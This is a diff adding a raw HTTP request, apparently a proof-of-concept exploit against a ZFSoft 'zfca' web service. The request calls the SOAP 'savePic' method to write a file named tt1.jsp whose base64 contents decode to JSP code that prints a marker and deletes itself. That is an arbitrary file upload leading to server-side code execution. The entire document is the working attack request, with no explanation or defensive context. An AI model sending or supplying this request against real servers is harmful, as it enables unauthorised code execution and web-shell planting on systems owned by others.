@@ -1,0 +1,28 @@
+POST /zfca/axis/RzptManage HTTP/1.1
+Host: 
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9
+Connection: keep-alive
+Content-Length: 795
+Content-Type: text/xml;charset=UTF-8
+Sec-Ch-Ua: "Google Chrome";v="105", "Not)A;Brand";v="8", "Chromium";v="105"
+Sec-Ch-Ua-Mobile: ?0
+Sec-Ch-Ua-Platform: "Windows"
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: none
+Sec-Fetch-User: ?1
+Soapaction: 
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
+
+<soapenv:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:pub="http://pubService.webServices.zfca.zfsoft.com">
+   <soapenv:Header/>
+   <soapenv:Body>
+      <pub:savePic soapenv:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+         <filepath xsi:type="soapenc:string" xmlns:soapenc="http://schemas.xmlsoap.org/soap/encoding/">tt1.jsp</filepath>
+         <bytes xsi:type="soapenc:base64Binary" xmlns:soapenc="http://schemas.xmlsoap.org/soap/encoding/">PCUgb3V0LnByaW50bG4oMTIzKTtuZXcgamF2YS5pby5GaWxlKGFwcGxpY2F0aW9uLmdldFJlYWxQYXRoKHJlcXVlc3QuZ2V0U2VydmxldFBhdGgoKSkpLmRlbGV0ZSgpOyU+</bytes>
+      </pub:savePic>
+   </soapenv:Body>
+</soapenv:Envelope>
